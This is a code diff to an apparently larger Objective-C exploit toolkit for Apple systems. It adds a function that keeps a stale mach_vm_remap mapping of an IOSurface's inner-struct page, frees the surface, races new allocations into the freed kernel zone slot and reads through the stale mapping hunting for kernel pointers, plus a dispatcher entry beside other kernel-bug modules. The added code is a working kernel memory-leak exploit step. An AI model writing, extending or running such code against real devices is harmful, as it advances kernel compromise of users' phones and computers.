@@ -5994,6 +5994,166 @@ NSString *ModAGXIndexSweep(void) {
     return out;
 }
 
+// ---- the missing piece: a stale vm_remap into the freed inner-struct page ---
+// The race now completes end to end (8 surfaces, 360 raced, 8/8 slots reused)
+// and produces nothing: no kernel pointer in the recycled slots.  The reason
+// is that without vm_remap the freed slot is simply taken by the next
+// IOSurface, which writes its own dimensions there.
+//
+// The public research is explicit that vm_remap is what makes it work: it
+// creates a second virtual mapping to the same PHYSICAL page, ABOVE the zone
+// allocator.  When the zone frees the slot the allocator does not know about
+// our extra mapping, so a same-type allocation reclaims the slot and its data
+// lands in a page we can still read through the remap.  That is how the leak
+// appears at +0x098 - the value the kernel writes into the reclaimed slot,
+// read through a mapping the allocator does not track.
+//
+// This does exactly that: create a surface, remap the page holding its inner
+// struct to a fresh address, free the surface, race new surfaces into the slot,
+// then read through the remap and report every value at every offset.
+NSString *ModIOSurfaceRemap(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+
+    uint64_t obj = (uint64_t)surf;
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) != 0) {
+        kptr_guard_armed = 0;
+        [out appendString:@"object unreadable\n"];
+        CFRelease(surf); return out;
+    }
+    uint64_t inner = *(uint64_t *)(obj + 0x08);
+    kptr_guard_armed = 0;
+    if (inner < 0x100000000ULL || inner > 0x7f0000000000ULL) {
+        [out appendFormat:@"bad inner %#llx\n",
+            (unsigned long long)inner];
+        CFRelease(surf); return out;
+    }
+    [out appendFormat:@"IOSurfaceRef=%#llx inner=%#llx\n",
+        (unsigned long long)obj, (unsigned long long)inner];
+
+    // verify the magic before remapping anything
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) != 0) {
+        kptr_guard_armed = 0;
+        [out appendString:@"inner unreadable\n"];
+        CFRelease(surf); return out;
+    }
+    uint64_t m1 = *(uint64_t *)(inner + 0x28);
+    uint64_t m2 = *(uint64_t *)(inner + 0x60);
+    uint64_t kp = *(uint64_t *)(inner + 0x58);
+    kptr_guard_armed = 0;
+    [out appendFormat:@"MUTZ=%#llx MUTZMUTZ=%#llx kptr=%#llx\n",
+        (unsigned long long)m1, (unsigned long long)m2,
+        (unsigned long long)kp];
+    if (m1 != 0x4d55545aULL) {
+        [out appendString:@"magic mismatch\n"];
+        CFRelease(surf); return out;
+    }
+
+    // page-align the inner struct's address for the remap
+    vm_address_t src = (vm_address_t)(inner & ~0xFFFULL);
+    mach_address_t dst = 0;
+    vm_prot_t cur = 0, max = 0;
+    kern_return_t kr = mach_vm_remap(mach_task_self(), &dst, 0x2000, 0xFFF,
+                                     VM_FLAGS_ANYWHERE, mach_task_self(), src,
+                                     FALSE, &cur, &max, VM_INHERIT_NONE);
+    [out appendFormat:@"mach_vm_remap(src=%#llx) -> kr=%#x dst=%#llx "
+                @"cur=%#x max=%#x\n",
+        (unsigned long long)src, kr, (unsigned long long)dst,
+        cur, max];
+    if (kr != KERN_SUCCESS || !dst) {
+        [out appendString:@"remap failed - cannot keep a stale mapping\n"];
+        CFRelease(surf); return out;
+    }
+
+    // what the remap sees before the free, as the reference
+    uint64_t off = inner - src;
+    [out appendFormat:@"inner is at remap+%#llx\n", (unsigned long long)off];
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) {
+        [out appendFormat:@"before free: remap+%#llx = %#llx (MUTZ)\n",
+            (unsigned long long)off, *(uint64_t *)(dst + off)];
+        kptr_guard_armed = 0;
+    } else kptr_guard_armed = 0;
+
+    // free the surface - the zone slot is recycled but our remap survives
+    CFRelease(surf);
+    AveLog(@"    remap: surface freed, racing reclaim");
+
+    // race new surfaces into the slot
+    const int NT = 3, NI = 120;
+    __block int raced = 0;
+    dispatch_group_t g = dispatch_group_create();
+    for (int t = 0; t < NT; t++) {
+        dispatch_group_async(g,
+            dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < NI; i++) {
+                IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                if (!s) continue;
+                __sync_fetch_and_add(&raced, 1);
+                CFRelease(s);
+                if ((i + 1) % 40 == 0) usleep(2000);
+            }
+        });
+    }
+    dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 30 * NSEC_PER_SEC));
+    AveLog(@"    remap: reclaim done, reading through the stale mapping");
+    [out appendFormat:@"raced %d surfaces into the slot\n", raced];
+
+    // read the whole remapped page and report every offset that holds a
+    // kernel-range value or a magic
+    int kptrs = 0, magics = 0;
+    for (int o = 0; o < 0x2000; o += 8) {
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        uint64_t v = *(uint64_t *)(dst + o);
+        kptr_guard_armed = 0;
+        if (v == 0x4d55545aULL || v == 0x4d55545a4d55545aULL) {
+            magics++;
+            [out appendFormat:@"  MUTZ at remap+%#04x = %#llx\n", o,
+                (unsigned long long)v];
+            continue;
+        }
+        uint32_t hi = (uint32_t)(v >> 32);
+        if (hi != 0xfffffff0 && hi != 0xfffffe00) continue;
+        if (v == 0xfffffff0ffffffffULL || v == 0xffffffffffffffffULL ||
+            v == 0xfffffff000000000ULL) continue;
+        uint32_t lo = (uint32_t)v;
+        if (lo == 0 || lo < 0x7000000u || lo > 0x8000000u) continue;
+        kptrs++;
+        [out appendFormat:@"  KERNEL POINTER at remap+%#04x = %#llx\n", o,
+            (unsigned long long)v];
+    }
+    [out appendFormat:@"through the stale remap: %d magics, %d kernel pointers\n",
+        magics, kptrs];
+
+    // and the value at the offset the research names, +0x098
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) {
+        [out appendFormat:@"remap+0x098 = %#llx (was 0x100 = width 256)\n",
+            (unsigned long long)*(uint64_t *)(dst + 0x98)];
+        kptr_guard_armed = 0;
+    } else kptr_guard_armed = 0;
+
+    vm_deallocate(mach_task_self(), dst, 0x2000);
+    [out appendString:@"iosurface remap done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -6073,6 +6233,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf reflect"])    return ModIOSurfaceReflect();
     if ([name hasPrefix:@"iosurf kptr"])       return ModIOSurfaceKptr();
     if ([name hasPrefix:@"iosurf race"])       return ModIOSurfaceRace();
+    if ([name hasPrefix:@"iosurf remap"])      return ModIOSurfaceRemap();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
     if ([name hasPrefix:@"vm copy"])           return ModVmCopyProbe();
     if ([name hasPrefix:@"agx index"])         return ModAGXIndexSweep();
